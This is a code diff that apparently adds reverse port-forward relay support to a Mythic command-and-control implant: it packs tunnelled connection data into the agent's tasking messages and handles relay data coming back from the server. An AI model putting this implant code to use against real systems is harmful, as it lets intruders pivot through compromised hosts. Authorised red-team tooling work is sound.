@@ -25,6 +25,11 @@
 #include "transport_http.h"   // W3: http_post_response
 #endif
 
+// W-D2: rportfwd relay data plane (only compiled when rportfwd selected)
+#ifdef INCLUDE_RPFWD
+#include "rpfwd.h"
+#endif
+
 // transport_smb.h declares the ALWAYS-COMPILED client half too (link/
 // relay from any transport); the server-half functions are only CALLED
 // under SMB_TRANSPORT, so an unconditional include is link-safe.
@@ -826,9 +831,23 @@ static BYTE* build_get_tasking_msg(PINSTANCE inst, DWORD* msg_len) {
     DWORD total = tlv_size(uuid_len) + tlv_size(action_len);
     if (del_buf && del_total > 0) total += tlv_size(del_total);
 
+#ifdef INCLUDE_RPFWD
+    // W-D2: poll listeners/conns and drain the upstream relay queue into
+    // TLV_TYPE_RPFWD (server_id-keyed entries; Mythic-side rportfwd.py makes
+    // the onward connections and streams data back down)
+    BYTE* rpf_buf = NULL;
+    DWORD rpf_len = 0;
+    rpfwd_poll(inst);
+    rpf_buf = rpfwd_build_upstream(inst, &rpf_len);
+    if (rpf_buf && rpf_len > 0) total += tlv_size(rpf_len);
+#endif
+
     BYTE* buf = (BYTE*)es_malloc(inst, total);
     if (!buf) {
         if (del_buf) es_free(inst, del_buf);
+#ifdef INCLUDE_RPFWD
+        if (rpf_buf) es_free(inst, rpf_buf);
+#endif
         return NULL;
     }
 
@@ -842,6 +861,13 @@ static BYTE* build_get_tasking_msg(PINSTANCE inst, DWORD* msg_len) {
         pos += tlv_size(del_total);
         es_free(inst, del_buf);
     }
+#ifdef INCLUDE_RPFWD
+    if (rpf_buf && rpf_len > 0) {
+        tlv_pack(buf + pos, TLV_TYPE_RPFWD, rpf_buf, rpf_len);
+        pos += tlv_size(rpf_len);
+        es_free(inst, rpf_buf);
+    }
+#endif
 
     *msg_len = pos;
     return buf;
@@ -1367,6 +1393,17 @@ VOID agent_main(PINSTANCE inst) {
             }
 #endif // SMB_TRANSPORT
         }
+
+#ifdef INCLUDE_RPFWD
+        // W-D2: downstream rportfwd relay data (Mythic-side onward
+        // connections streaming back): [server_id][exit][len][data] entries
+        if (tasks && tasks_len > 0) {
+            DWORD rpf_down_len = 0;
+            BYTE* rpf_down = tlv_find(tasks, tasks_len, TLV_TYPE_RPFWD, &rpf_down_len);
+            if (rpf_down && rpf_down_len > 0)
+                rpfwd_handle_downstream(inst, rpf_down, rpf_down_len);
+        }
+#endif
 
         if (tasks) es_free(inst, tasks);
 
